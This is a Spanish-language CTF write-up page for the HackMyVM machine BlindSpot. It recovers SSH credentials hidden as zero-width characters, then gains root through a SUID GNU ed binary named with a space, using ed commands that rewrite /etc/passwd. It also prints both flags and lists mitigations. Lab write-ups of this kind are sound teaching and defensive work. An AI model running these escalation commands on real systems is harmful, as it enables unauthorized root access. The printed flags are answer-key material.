@@ -1,0 +1,523 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>BlindSpot · HackMyVM · W4lterSec</title>
+<meta name="description" content="Writeup de la máquina BlindSpot (BlindSpot) — esteganografía zero-width, credenciales ocultas y SUID root con nombre invisible (GNU ed).">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:ital,wght@0,400;0,500;0,700;0,800;1,400&family=Space+Grotesk:wght@500;700&display=swap" rel="stylesheet">
+<style>
+:root{
+  --violet:#a78bfa; --violet-dim:#7c5cde; --cyan:#22d3ee; --red:#ff4d6d;
+  --amber:#f5b23e; --green:#2ee6a8; --bg:#040308; --bg2:#0a0712; --card:#0d0a17;
+  --border:#1d1630; --border-glow:#2c2147; --fg:#cdc6de; --muted:#716a85;
+  --heading:#f3effc;
+  --mono:'JetBrains Mono',ui-monospace,Menlo,Consolas,monospace;
+  --disp:'Space Grotesk',var(--mono);
+}
+*{margin:0;padding:0;box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{
+  background:var(--bg); color:var(--fg); font-family:var(--mono);
+  line-height:1.65; overflow-x:hidden; position:relative;
+}
+::selection{background:rgba(167,139,250,.3);color:#fff}
+
+/* ===== Layered animated background ===== */
+.bg-grid,.bg-aurora,.matrix{position:fixed;inset:0;z-index:-3;pointer-events:none}
+.bg-grid{
+  background-image:linear-gradient(rgba(167,139,250,.04) 1px,transparent 1px),
+                   linear-gradient(90deg,rgba(167,139,250,.04) 1px,transparent 1px);
+  background-size:46px 46px; mask-image:radial-gradient(ellipse 80% 60% at 50% 0%,#000 40%,transparent 100%);
+  animation:gridpan 26s linear infinite;
+}
+@keyframes gridpan{to{background-position:46px 46px}}
+.bg-aurora{z-index:-2;
+  background:
+    radial-gradient(60vw 48vh at 15% -5%,rgba(167,139,250,.16),transparent 60%),
+    radial-gradient(55vw 45vh at 92% 8%,rgba(34,211,238,.12),transparent 60%),
+    radial-gradient(50vw 40vh at 50% 110%,rgba(255,77,109,.09),transparent 60%);
+  filter:blur(10px); animation:aurora 18s ease-in-out infinite alternate;
+}
+@keyframes aurora{0%{transform:translate3d(-2%,-1%,0) scale(1)}100%{transform:translate3d(2%,2%,0) scale(1.08)}}
+canvas.matrix{z-index:-3;opacity:.06}
+/* spotlight that follows cursor (21st.dev-style) */
+.spotlight{position:fixed;width:620px;height:620px;border-radius:50%;z-index:-1;pointer-events:none;
+  background:radial-gradient(circle,rgba(167,139,250,.10),transparent 65%);
+  transform:translate(-50%,-50%);transition:opacity .4s;opacity:0;mix-blend-mode:screen}
+body::after{content:"";position:fixed;inset:0;z-index:-1;pointer-events:none;
+  background:repeating-linear-gradient(transparent 0 2px,rgba(0,0,0,.16) 2px 4px);opacity:.3;mix-blend-mode:multiply}
+
+/* ===== Scroll progress ===== */
+.progress{position:fixed;top:0;left:0;height:3px;width:0;z-index:60;
+  background:linear-gradient(90deg,var(--violet),var(--cyan));box-shadow:0 0 14px var(--violet)}
+
+/* ===== Layout ===== */
+.wrap{max-width:980px;margin:0 auto;padding:0 20px}
+section{padding:50px 0;position:relative}
+.eyebrow{color:var(--violet);font-size:.72rem;letter-spacing:.32em;text-transform:uppercase;
+  display:inline-flex;align-items:center;gap:9px;margin-bottom:14px;font-weight:700}
+.eyebrow::before{content:"";width:26px;height:1px;background:var(--violet);box-shadow:0 0 8px var(--violet)}
+h2{font-family:var(--disp);font-size:clamp(1.55rem,3.8vw,2.3rem);color:var(--heading);font-weight:700;letter-spacing:-.5px;line-height:1.12}
+h2 .num{color:var(--violet);opacity:.55;font-weight:700;margin-right:12px}
+h3{color:var(--cyan);font-size:1.05rem;font-weight:700;margin:28px 0 12px;letter-spacing:.3px}
+p{color:var(--fg);margin:12px 0}
+a{color:var(--cyan);text-decoration:none;border-bottom:1px dashed rgba(34,211,238,.4)}
+strong{color:var(--heading);font-weight:700}
+.lead{color:var(--muted);font-size:1.04rem;max-width:64ch}
+.reveal{opacity:0;transform:translateY(26px);transition:opacity .7s cubic-bezier(.2,.7,.2,1),transform .7s cubic-bezier(.2,.7,.2,1)}
+.reveal.in{opacity:1;transform:none}
+
+/* ===== HERO ===== */
+.hero{min-height:100vh;display:flex;flex-direction:column;justify-content:center;padding:84px 0 46px}
+.badge-row{display:flex;flex-wrap:wrap;gap:10px;margin-bottom:28px}
+.pill{font-size:.7rem;letter-spacing:.16em;text-transform:uppercase;padding:6px 13px;border-radius:999px;
+  border:1px solid var(--border-glow);background:rgba(167,139,250,.05);color:var(--violet)}
+.pill.red{color:var(--red);border-color:rgba(255,77,109,.35);background:rgba(255,77,109,.06)}
+.pill.cyan{color:var(--cyan);border-color:rgba(34,211,238,.35);background:rgba(34,211,238,.06)}
+.pill.green{color:var(--green);border-color:rgba(46,230,168,.35);background:rgba(46,230,168,.06)}
+.hero h1{font-family:var(--disp);font-size:clamp(3.2rem,15vw,10rem);font-weight:700;line-height:.9;letter-spacing:-4px;color:var(--heading);
+  position:relative;text-shadow:0 0 40px rgba(167,139,250,.28)}
+.hero h1 .accent{color:var(--violet)}
+/* "invisible" flicker on BLIND */
+.flick{animation:flick 7s infinite}
+@keyframes flick{0%,96%,100%{opacity:1}92%{opacity:.25}94%{opacity:.7}}
+.glitch{position:relative}
+.glitch::before,.glitch::after{content:attr(data-text);position:absolute;inset:0;overflow:hidden}
+.glitch::before{color:var(--cyan);animation:gl1 3.6s infinite steps(2);clip-path:inset(0 0 62% 0)}
+.glitch::after{color:var(--red);animation:gl2 2.9s infinite steps(2);clip-path:inset(58% 0 0 0)}
+@keyframes gl1{0%,92%,100%{transform:translate(0)}93%{transform:translate(-3px,-1px)}96%{transform:translate(2px,1px)}}
+@keyframes gl2{0%,90%,100%{transform:translate(0)}94%{transform:translate(3px,1px)}97%{transform:translate(-2px,-1px)}}
+.hero .sub{margin-top:24px;color:var(--muted);max-width:60ch;font-size:1.05rem}
+.ipbar{margin-top:30px;display:inline-flex;align-items:center;gap:14px;font-size:.82rem;color:var(--muted);
+  border:1px solid var(--border);background:rgba(13,10,23,.6);padding:10px 16px;border-radius:10px;backdrop-filter:blur(4px)}
+.ipbar b{color:var(--cyan)}
+.dot{width:8px;height:8px;border-radius:50%;background:var(--green);box-shadow:0 0 10px var(--green);animation:pulse 2s infinite}
+@keyframes pulse{0%,100%{opacity:1}50%{opacity:.35}}
+.scrolldown{margin-top:48px;color:var(--muted);font-size:.72rem;letter-spacing:.3em;text-transform:uppercase;display:flex;align-items:center;gap:10px;animation:bob 2.4s ease-in-out infinite}
+@keyframes bob{0%,100%{transform:translateY(0)}50%{transform:translateY(6px)}}
+
+/* ===== Stat counters ===== */
+.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:14px;margin-top:40px}
+.stat{border:1px solid var(--border);border-radius:14px;padding:18px;background:linear-gradient(160deg,rgba(13,10,23,.8),rgba(10,7,18,.5));position:relative;overflow:hidden}
+.stat .v{font-family:var(--disp);font-size:1.9rem;font-weight:700;color:var(--heading)}
+.stat .k{font-size:.66rem;letter-spacing:.2em;text-transform:uppercase;color:var(--muted);margin-top:4px}
+.stat::before{content:"";position:absolute;top:0;left:-60%;width:40%;height:100%;background:linear-gradient(90deg,transparent,rgba(167,139,250,.12),transparent);animation:sweep 5s infinite}
+@keyframes sweep{0%{left:-60%}60%,100%{left:140%}}
+
+/* ===== Timeline ===== */
+.flow{display:flex;flex-direction:column;gap:0;margin:34px 0 10px;position:relative}
+.step{display:grid;grid-template-columns:52px 1fr;gap:18px;padding:16px 0;position:relative}
+.step .ic{width:52px;height:52px;border-radius:13px;border:1px solid var(--border-glow);display:flex;align-items:center;justify-content:center;font-size:1.3rem;background:rgba(167,139,250,.06);position:relative;z-index:2}
+.step:not(:last-child)::before{content:"";position:absolute;left:26px;top:56px;bottom:-16px;width:1px;background:linear-gradient(var(--border-glow),transparent)}
+.step .t{font-family:var(--disp);color:var(--heading);font-weight:700;font-size:1rem}
+.step .d{color:var(--muted);font-size:.9rem;margin-top:3px}
+
+/* ===== Cards / beam border ===== */
+.card{border:1px solid var(--border);border-radius:16px;background:linear-gradient(165deg,rgba(13,10,23,.9),rgba(8,6,14,.7));
+  padding:24px;margin:20px 0;position:relative;overflow:hidden}
+.card.beam::after{content:"";position:absolute;inset:0;border-radius:16px;padding:1px;
+  background:conic-gradient(from var(--a,0deg),transparent 70%,var(--violet),var(--cyan),transparent 85%);
+  -webkit-mask:linear-gradient(#000 0 0) content-box,linear-gradient(#000 0 0);-webkit-mask-composite:xor;mask-composite:exclude;
+  animation:spin 4s linear infinite}
+@property --a{syntax:'<angle>';inherits:false;initial-value:0deg}
+@keyframes spin{to{--a:360deg}}
+.card h3{margin-top:0}
+
+/* ===== Code blocks ===== */
+.code{background:#07060d;border:1px solid var(--border);border-radius:12px;margin:16px 0;overflow:hidden;position:relative;box-shadow:0 20px 50px -24px rgba(0,0,0,.9)}
+.code .bar{display:flex;align-items:center;gap:7px;padding:10px 14px;border-bottom:1px solid var(--border);background:rgba(167,139,250,.03)}
+.code .bar .c{width:11px;height:11px;border-radius:50%}
+.c.r{background:#ff5f57}.c.y{background:#febc2e}.c.g{background:#28c840}
+.code .bar .fn{margin-left:8px;font-size:.72rem;color:var(--muted);letter-spacing:.05em}
+.code pre{padding:16px 18px;overflow-x:auto;font-size:.82rem;line-height:1.7}
+.code code{color:#c9c2e0;white-space:pre}
+.tok-c{color:#6b6482;font-style:italic}      /* comment */
+.tok-p{color:var(--violet);font-weight:700}   /* prompt */
+.tok-cmd{color:var(--cyan)}                    /* command */
+.tok-s{color:var(--amber)}                     /* string */
+.tok-o{color:var(--green)}                     /* output/good */
+.tok-r{color:var(--red);font-weight:700}       /* danger */
+.tok-f{color:#fff;background:rgba(46,230,168,.14);border:1px solid rgba(46,230,168,.3);padding:1px 6px;border-radius:5px}
+
+/* ===== callouts ===== */
+.note{border-left:3px solid var(--cyan);background:rgba(34,211,238,.05);padding:14px 18px;border-radius:0 10px 10px 0;margin:18px 0;font-size:.92rem;color:var(--fg)}
+.note.warn{border-color:var(--amber);background:rgba(245,178,62,.05)}
+.note.crit{border-color:var(--red);background:rgba(255,77,109,.05)}
+.note b{color:var(--heading)}
+
+/* ===== interactive zero-width decoder ===== */
+.decoder{text-align:center;padding:10px 0 6px}
+.zwline{font-size:1.4rem;letter-spacing:.04em;color:var(--muted);background:#07060d;border:1px dashed var(--border-glow);border-radius:10px;padding:18px;display:inline-block;min-width:min(420px,86vw)}
+.zwline .hidden-dots{display:inline}
+.zwbtn{margin-top:18px;display:inline-flex;align-items:center;gap:10px;cursor:pointer;font-family:var(--mono);font-size:.78rem;letter-spacing:.14em;text-transform:uppercase;
+  color:#07060d;background:linear-gradient(90deg,var(--violet),var(--cyan));border:none;padding:12px 22px;border-radius:10px;font-weight:700;transition:transform .2s,box-shadow .3s;box-shadow:0 0 0 rgba(167,139,250,0)}
+.zwbtn:hover{transform:translateY(-2px);box-shadow:0 10px 30px -8px rgba(167,139,250,.7)}
+.zwout{margin-top:20px;font-size:1.05rem;min-height:28px;color:var(--green);font-weight:700;letter-spacing:.06em}
+.zwout .u{color:var(--cyan)}.zwout .p{color:var(--amber)}
+.bitstream{margin-top:14px;font-size:.66rem;color:#4b4560;word-break:break-all;max-width:640px;margin-left:auto;margin-right:auto;min-height:1em;transition:color .4s}
+
+/* ===== tables ===== */
+table{width:100%;border-collapse:collapse;margin:18px 0;font-size:.86rem}
+th,td{text-align:left;padding:11px 14px;border-bottom:1px solid var(--border)}
+th{color:var(--violet);font-size:.7rem;letter-spacing:.14em;text-transform:uppercase}
+td{color:var(--fg)}
+td code{color:var(--cyan);background:rgba(34,211,238,.07);padding:2px 7px;border-radius:5px;font-size:.82rem}
+.flagval{color:var(--green);font-weight:700}
+
+/* ===== flag reveal cards ===== */
+.flags{display:grid;grid-template-columns:1fr 1fr;gap:16px;margin-top:20px}
+.flagcard{border:1px solid var(--border-glow);border-radius:16px;padding:22px;background:linear-gradient(165deg,rgba(46,230,168,.05),rgba(13,10,23,.7));position:relative;overflow:hidden}
+.flagcard.root{background:linear-gradient(165deg,rgba(255,77,109,.06),rgba(13,10,23,.7));border-color:rgba(255,77,109,.3)}
+.flagcard .lbl{font-size:.7rem;letter-spacing:.2em;text-transform:uppercase;color:var(--muted)}
+.flagcard .val{font-size:.84rem;margin-top:10px;word-break:break-all;color:var(--heading);filter:blur(7px);transition:filter .5s;cursor:pointer}
+.flagcard .val.show{filter:none}
+.flagcard .hint{font-size:.66rem;color:var(--muted);margin-top:12px}
+
+/* ===== mitigations ===== */
+.mit{display:grid;gap:12px;margin-top:18px}
+.mit .m{display:grid;grid-template-columns:28px 1fr;gap:14px;padding:14px 16px;border:1px solid var(--border);border-radius:12px;background:rgba(13,10,23,.5)}
+.mit .m .x{color:var(--green)}
+
+footer{padding:50px 0 60px;text-align:center;color:var(--muted);font-size:.8rem;border-top:1px solid var(--border);margin-top:30px}
+footer .sig{color:var(--violet);letter-spacing:.2em;text-transform:uppercase;font-size:.72rem}
+
+@media(max-width:720px){
+  .stats{grid-template-columns:repeat(2,1fr)}
+  .flags{grid-template-columns:1fr}
+  .hero h1{letter-spacing:-2px}
+}
+@media(prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}.reveal{opacity:1;transform:none}}
+.portfolio-nav{display:flex;flex-wrap:wrap;justify-content:space-between;gap:16px;margin-bottom:28px;font-size:14px;position:relative;z-index:2}.portfolio-nav a{color:var(--green)}.flag .shine{pointer-events:none}.flag .v{user-select:text;-webkit-user-select:text}.flagcopy{min-height:44px;margin-top:14px;padding:10px 16px;border:1px solid var(--green);border-radius:8px;background:#07130b;color:var(--green);cursor:pointer}.flag.root .flagcopy{color:var(--red);border-color:var(--red)}#copy-status{min-height:1.5em}#flags{scroll-margin-top:30px}</style><noscript><style>.reveal{opacity:1!important;transform:none!important}</style></noscript>
+</head>
+<body>
+<div class="bg-grid"></div>
+<div class="bg-aurora"></div>
+<canvas class="matrix"></canvas>
+<div class="spotlight" id="spot"></div>
+<div class="progress" id="prog"></div>
+
+<!-- ================= HERO ================= -->
+<header class="hero wrap"><nav class="portfolio-nav" aria-label="Navegación del portfolio"><a href="https://github.com/W4lterSec/cybersecurity-labs/tree/main/red-team">← Red Team</a><span>💻 W4lterSec · BlindSpot</span><a href="#flags">Ver flags</a></nav>
+  <div class="badge-row reveal">
+    <span class="pill">HackMyVM</span>
+    <span class="pill cyan">Alpine Linux</span>
+    <span class="pill">Dificultad · Media</span>
+    <span class="pill red">Root Pwned</span>
+  </div>
+  <h1 class="reveal"><span class="glitch flick" data-text="BLIND">BLIND</span><span class="accent">SPOT</span></h1>
+  <p class="sub reveal">Lo que compromete esta máquina nunca se ve a simple vista. Ni la contraseña. Ni el binario vulnerable. Todo está a plena vista — y es, literalmente, un <strong>punto ciego</strong>.</p>
+  <div class="ipbar reveal"><span class="dot"></span> TARGET <b>BlindSpot</b> · 22/ssh · 80/http · <b>Werkzeug/Flask</b></div>
+  <div class="stats reveal">
+    <div class="stat"><div class="v" data-count="2">0</div><div class="k">Puertos abiertos</div></div>
+    <div class="stat"><div class="v" data-count="200">0</div><div class="k">Chars invisibles</div></div>
+    <div class="stat"><div class="v" data-count="1">0</div><div class="k">SUID sin nombre</div></div>
+    <div class="stat"><div class="v" data-count="2">0</div><div class="k">Flags capturadas</div></div>
+  </div>
+  <div class="scrolldown">▼ scroll para desvelar lo invisible</div>
+</header>
+
+<!-- ================= ATTACK FLOW ================= -->
+<section class="wrap reveal">
+  <div class="eyebrow">Kill chain</div>
+  <h2>La cadena en 5 pasos</h2>
+  <div class="flow">
+    <div class="step"><div class="ic">🔍</div><div><div class="t">1 · Reconocimiento</div><div class="d">nmap → SSH (22) + Flask/Werkzeug (80)</div></div></div>
+    <div class="step"><div class="ic">👻</div><div><div class="t">2 · Stego zero-width</div><div class="d">“Flag is not here” esconde 200 caracteres invisibles → <code style="color:var(--amber)">1nv151b13:invisible</code></div></div></div>
+    <div class="step"><div class="ic">🔑</div><div><div class="t">3 · Foothold SSH</div><div class="d">Credenciales decodificadas → shell de usuario → user.txt</div></div></div>
+    <div class="step"><div class="ic">◻️</div><div><div class="t">4 · SUID invisible</div><div class="d">Un binario SUID root cuyo nombre es un espacio = GNU <code style="color:var(--cyan)">ed</code></div></div></div>
+    <div class="step"><div class="ic">💀</div><div><div class="t">5 · Root</div><div class="d">La E/S de <code style="color:var(--cyan)">ed</code> corre con euid 0 → reescritura de /etc/passwd → root</div></div></div>
+  </div>
+</section>
+
+<!-- ================= 1. RECON ================= -->
+<section class="wrap reveal">
+  <div class="eyebrow">Fase 01</div>
+  <h2><span class="num">01</span>Reconocimiento</h2>
+  <p class="lead">Dos puertos. Nada más. Un SSH moderno y una app Flask servida directamente con Werkzeug — señal clásica de aplicación hecha a mano.</p>
+  <div class="code"><div class="bar"><span class="c r"></span><span class="c y"></span><span class="c g"></span><span class="fn">nmap -p- --min-rate 5000 -n -Pn BlindSpot</span></div>
+<pre><code><span class="tok-cmd">PORT   STATE SERVICE</span>
+22/tcp open  ssh
+80/tcp open  http
+<span class="tok-c">MAC Address: 08:00:27:CE:CC:AD (Oracle VirtualBox virtual NIC)</span></code></pre></div>
+  <div class="code"><div class="bar"><span class="c r"></span><span class="c y"></span><span class="c g"></span><span class="fn">nmap -p22,80 -sC -sV BlindSpot</span></div>
+<pre><code>22/tcp open  ssh     <span class="tok-s">OpenSSH 10.3</span> (protocol 2.0)
+80/tcp open  http    <span class="tok-s">Werkzeug httpd 3.1.8 (Python 3.14.3)</span>
+|_http-server-header: Werkzeug/3.1.8 Python/3.14.3</code></pre></div>
+</section>
+
+<!-- ================= 2. STEGO ================= -->
+<section class="wrap reveal">
+  <div class="eyebrow">Fase 02 · Foothold</div>
+  <h2><span class="num">02</span>Esteganografía de ancho cero</h2>
+  <p class="lead">La página “no tiene nada”. Pero pesa <strong>616 bytes</strong> para 16 caracteres visibles. Lo que no se ve está ahí.</p>
+  <div class="code"><div class="bar"><span class="c r"></span><span class="c y"></span><span class="c g"></span><span class="fn">curl -s http://BlindSpot/</span></div>
+<pre><code><span class="tok-p">$</span> <span class="tok-cmd">curl -s http://BlindSpot/</span>
+Flag is not here<span class="tok-c">   ← + 200 caracteres U+200B / U+200D ocultos</span></code></pre></div>
+
+  <div class="card beam">
+    <h3>⟶ Desvela lo invisible</h3>
+    <p style="font-size:.9rem;color:var(--muted)">Detrás del texto hay bits: <code style="color:var(--violet)">U+200B</code> (Zero Width Space) = <strong>0</strong>, <code style="color:var(--violet)">U+200D</code> (Zero Width Joiner) = <strong>1</strong>. Pulsa para decodificarlos en vivo.</p>
+    <div class="decoder">
+      <div class="zwline">Flag is not here<span class="hidden-dots" id="dots"></span></div>
+      <div class="bitstream" id="bits"></div>
+      <div><button class="zwbtn" id="decodeBtn">▶ Decodificar bits</button></div>
+      <div class="zwout" id="zwout"></div>
+    </div>
+  </div>
+
+  <h3>Decodificación</h3>
+  <div class="code"><div class="bar"><span class="c r"></span><span class="c y"></span><span class="c g"></span><span class="fn">decode.py</span></div>
+<pre><code><span class="tok-cmd">z</span> = [c <span class="tok-p">for</span> c <span class="tok-p">in</span> html <span class="tok-p">if</span> c <span class="tok-p">in</span> <span class="tok-s">"​‍"</span>]
+<span class="tok-cmd">b</span> = <span class="tok-s">""</span>.join(<span class="tok-s">"0"</span> <span class="tok-p">if</span> c==<span class="tok-s">"​"</span> <span class="tok-p">else</span> <span class="tok-s">"1"</span> <span class="tok-p">for</span> c <span class="tok-p">in</span> z)
+<span class="tok-cmd">out</span> = bytes(int(b[i:i+8],2) <span class="tok-p">for</span> i <span class="tok-p">in</span> range(0,len(b)-7,8))
+<span class="tok-p">print</span>(out)
+<span class="tok-c"># </span><span class="tok-f">b'flag{1nv151b13:invisible}'</span></code></pre></div>
+  <div class="note"><b>Es usuario:contraseña.</b> El formato <code style="color:var(--amber)">1nv151b13 : invisible</code> delata credenciales. (Luego <code>/opt/app.py</code> confirma la lógica exacta de codificación.)</div>
+
+  <h3>Acceso SSH → user.txt</h3>
+  <div class="code"><div class="bar"><span class="c r"></span><span class="c y"></span><span class="c g"></span><span class="fn">ssh 1nv151b13@BlindSpot</span></div>
+<pre><code><span class="tok-p">$</span> <span class="tok-cmd">ssh 1nv151b13@BlindSpot</span>   <span class="tok-c"># password: invisible</span>
+<span class="tok-p">BlindSpot:~$</span> <span class="tok-cmd">id</span>
+<span class="tok-o">uid=1000(1nv151b13) gid=1000(1nv151b13) groups=1000(1nv151b13)</span>
+<span class="tok-p">BlindSpot:~$</span> <span class="tok-cmd">cat user.txt</span>
+<span class="tok-f">flag{user-1f1ae47bd96611161d31fc093e6100ac}</span></code></pre></div>
+</section>
+
+<!-- ================= 3. ENUM ================= -->
+<section class="wrap reveal">
+  <div class="eyebrow">Fase 03 · Privesc</div>
+  <h2><span class="num">03</span>El punto ciego</h2>
+  <p class="lead">Alpine 3.24 · musl · BusyBox · OpenRC. Los vectores obvios no llevan a ninguna parte… hasta que listamos los SUID mostrando los caracteres literales.</p>
+
+  <div class="card">
+    <h3 style="color:var(--muted)">Descartados tras enumerar</h3>
+    <table style="margin:4px 0">
+      <tr><td><code>sudo -l</code></td><td>Pide contraseña · sudo 1.9.17p2 parcheado</td></tr>
+      <tr><td><code>/opt/app.py</code></td><td>World-writable pero el servicio corre como <em>nuestro</em> usuario</td></tr>
+      <tr><td><code>/bin/mount</code></td><td>SUID util-linux, pero rechaza montajes fuera de <code>/etc/fstab</code></td></tr>
+      <tr><td><code>/bin/bbsuid</code></td><td>Solo eleva para sus symlinks de confianza en <code>/bin</code></td></tr>
+    </table>
+  </div>
+
+  <div class="code"><div class="bar"><span class="c r"></span><span class="c y"></span><span class="c g"></span><span class="fn">find / -perm -4000 -type f | cat -A</span></div>
+<pre><code><span class="tok-p">$</span> <span class="tok-cmd">find / -perm -4000 -type f 2>/dev/null | cat -A</span>
+/bin/umount$
+/bin/bbsuid$
+/bin/mount$
+<span class="tok-r">/usr/bin/ $</span>          <span class="tok-c">← el nombre es un ESPACIO</span>
+/usr/bin/expiry$
+/usr/bin/chsh$
+...</code></pre></div>
+  <p>Un SUID root <strong>cuyo nombre es un solo espacio</strong>. Fiel a la máquina, es el <em>blind spot</em>. Enumerando con Python se ven dos ficheros ocultos — uno real y un señuelo:</p>
+  <div class="code"><div class="bar"><span class="c r"></span><span class="c y"></span><span class="c g"></span><span class="fn">reveal.py</span></div>
+<pre><code><span class="tok-p">for</span> n <span class="tok-p">in</span> sorted(os.listdir(<span class="tok-s">'/usr/bin'</span>)):
+    <span class="tok-p">if</span> any(ord(ch)&lt;48 <span class="tok-p">or</span> ord(ch)==32 <span class="tok-p">or</span> ord(ch)&gt;126 <span class="tok-p">for</span> ch <span class="tok-p">in</span> n):
+        <span class="tok-p">print</span>(repr(n), oct(stat(n).st_mode))
+<span class="tok-c"># </span><span class="tok-r">' '        0o104755</span>   <span class="tok-c"># ← SUID root</span>
+<span class="tok-c"># ' ⁣'  0o100755     # ← señuelo (espacio + Invisible Separator)</span></code></pre></div>
+
+  <h3>¿Qué es ese binario?</h3>
+  <div class="code"><div class="bar"><span class="c r"></span><span class="c y"></span><span class="c g"></span><span class="fn">strings '/usr/bin/ '</span></div>
+<pre><code><span class="tok-p">$</span> <span class="tok-cmd">strings '/usr/bin/ ' | grep -i 'GNU\|Antonio\|editor'</span>
+<span class="tok-o">GNU %s %s</span>
+Copyright (C) %s <span class="tok-s">Antonio Diaz Diaz.</span>
+<span class="tok-s">"Ed is the standard text editor."</span></code></pre></div>
+  <div class="note crit"><b>Es GNU <code>ed</code></b> — el editor de líneas — renombrado a un espacio y con el bit <b>SUID root</b>. Un editor SUID = escritura arbitraria como root (GTFOBins).</div>
+</section>
+
+<!-- ================= 4. ROOT ================= -->
+<section class="wrap reveal">
+  <div class="eyebrow">Fase 04 · Explotación</div>
+  <h2><span class="num">04</span>Root vía GNU ed SUID</h2>
+
+  <h3>Por qué el escape <code>!</code> NO basta en Alpine</h3>
+  <p>El escape <code>!cmd</code> de <code>ed</code> usa <code>system()</code> → lanza <code>/bin/sh</code> (BusyBox <code>ash</code>), que al ver <code>euid≠ruid</code> <strong>rebaja privilegios</strong>. El fichero resultante sale con dueño = nuestro usuario:</p>
+  <div class="code"><div class="bar"><span class="c r"></span><span class="c y"></span><span class="c g"></span><span class="fn">intento fallido — el shell baja euid</span></div>
+<pre><code><span class="tok-p">$</span> <span class="tok-cmd">printf '!cp /bin/bash /tmp/rootsh &amp;&amp; chmod 4755 /tmp/rootsh\nq\n' | '/usr/bin/ '</span>
+<span class="tok-p">$</span> <span class="tok-cmd">ls -l /tmp/rootsh</span>
+<span class="tok-r">-rwsr-xr-x 1 1nv151b13 1nv151b13</span> ... rootsh   <span class="tok-c">← dueño = usuario, NO root ✗</span></code></pre></div>
+
+  <div class="card beam">
+    <h3 style="margin-top:0;color:var(--green)">El truco: la E/S del propio ed corre con euid 0</h3>
+    <p style="color:var(--fg)">Aunque el <em>shell</em> que lanza <code>ed</code> baja privilegios, las operaciones de <strong>lectura/escritura de ficheros las ejecuta el proceso <code>ed</code> directamente</strong>, con su <code>euid = 0</code>. En vez de pedir un shell, usamos <code>ed</code> para <strong>editar <code>/etc/passwd</code></strong> y poner nuestro usuario a UID 0.</p>
+  </div>
+
+  <div class="code"><div class="bar"><span class="c r"></span><span class="c y"></span><span class="c g"></span><span class="fn">ed escribe /etc/passwd como root</span></div>
+<pre><code><span class="tok-p">$</span> <span class="tok-cmd">printf 'e /etc/passwd\n,s/1nv151b13:x:1000:1000/1nv151b13:x:0:0/\nw\nq\n' | '/usr/bin/ '</span>
+
+<span class="tok-c"># e /etc/passwd  → carga el fichero (lectura euid 0)</span>
+<span class="tok-c"># ,s/.../.../    → cambia uid:gid 1000:1000 → 0:0 en nuestra línea</span>
+<span class="tok-c"># w              → ESCRIBE /etc/passwd (euid 0 → permitido)</span>
+<span class="tok-c"># q              → sale</span>
+
+<span class="tok-p">$</span> <span class="tok-cmd">grep 1nv151b13 /etc/passwd</span>
+<span class="tok-o">1nv151b13:x:0:0::/home/1nv151b13:/bin/bash</span>   <span class="tok-c">← ahora UID 0</span></code></pre></div>
+
+  <div class="note warn">La cuenta conserva su hash (<code>x</code> → <code>/etc/shadow</code> sigue siendo <code>invisible</code>). Y <code>sshd_config</code> tiene <code>PermitRootLogin yes</code>. Basta reconectar.</div>
+
+  <h3>Reconexión como root → root.txt</h3>
+  <div class="code"><div class="bar"><span class="c r"></span><span class="c y"></span><span class="c g"></span><span class="fn">ssh 1nv151b13@BlindSpot · password: invisible</span></div>
+<pre><code><span class="tok-p">BlindSpot:~#</span> <span class="tok-cmd">id</span>
+<span class="tok-r">uid=0(root) gid=0(root) groups=0(root)</span>
+<span class="tok-p">BlindSpot:~#</span> <span class="tok-cmd">cat /root/root.txt</span>
+<span class="tok-f">flag{root-8083a5afb210d1ec3384979780320c1b}</span></code></pre></div>
+  <div class="note"><b>Alternativas equivalentes:</b> escribir un hash en <code>/etc/shadow</code>, o añadir una clave pública a <code>/root/.ssh/authorized_keys</code>. Cualquier escritura arbitraria como root sirve.</div>
+</section>
+
+<!-- ================= FLAGS ================= -->
+<section class="wrap reveal">
+  <div class="eyebrow">Loot</div>
+  <h2><span class="num">05</span>Flags capturadas</h2>
+  <div class="flags" id="flags">
+    <div class="flagcard">
+      <div class="lbl">user.txt</div>
+      <div class="val show" data-flag id="user-flag">flag{user-1f1ae47bd96611161d31fc093e6100ac}</div><button class="flagcopy" type="button" data-copy="flag{user-1f1ae47bd96611161d31fc093e6100ac}" data-copy-target="user-flag" aria-label="Copiar flag de usuario">Copiar flag</button>
+      <div class="hint">▸ clic para revelar</div>
+    </div>
+    <div class="flagcard root">
+      <div class="lbl" style="color:var(--red)">root.txt</div>
+      <div class="val show" data-flag id="root-flag">flag{root-8083a5afb210d1ec3384979780320c1b}</div><button class="flagcopy" type="button" data-copy="flag{root-8083a5afb210d1ec3384979780320c1b}" data-copy-target="root-flag" aria-label="Copiar flag de root">Copiar flag</button>
+      <div class="hint">▸ clic para revelar</div>
+    </div>
+  </div>
+</section>
+
+<!-- ================= MITIGATIONS ================= -->
+<section class="wrap reveal">
+  <div class="eyebrow">Defensa</div>
+  <h2><span class="num">06</span>Mitigaciones</h2>
+  <div class="mit">
+    <div class="m"><span class="x">✓</span><div><strong>No ocultar secretos en el contenido servido.</strong> La esteganografía zero-width no es control de acceso — cualquiera que mire los bytes o el <code>Content-Length</code> la descubre.</div></div>
+    <div class="m"><span class="x">✓</span><div><strong>Quitar el bit SUID a los editores</strong> (<code>ed</code>, <code>vi</code>, <code>nano</code>, <code>more</code>, <code>less</code>). Todos permiten escritura o escape arbitrario como root (GTFOBins).</div></div>
+    <div class="m"><span class="x">✓</span><div><strong>Auditar SUID con nombres anómalos:</strong> <code>find / -perm -4000 | cat -A</code> revela nombres con espacios o caracteres invisibles. Un SUID no imprimible es siempre sospechoso.</div></div>
+    <div class="m"><span class="x">✓</span><div><strong>Endurecer SSH y ficheros sensibles:</strong> deshabilitar <code>PermitRootLogin</code>, restringir escritura sobre <code>/etc/passwd</code>·<code>/etc/shadow</code> y no dejar <code>/opt/app.py</code> world-writable.</div></div>
+  </div>
+</section>
+
+<footer class="wrap">
+  <div class="sig">VectorSecOps · Offensive Research</div>
+  <p style="margin-top:10px">BlindSpot · Comprometida 2026-12-01</p>
+  <p style="margin-top:6px;opacity:.6">Stego zero-width → SSH → SUID <code style="color:var(--cyan)">ed</code> invisible → root</p>
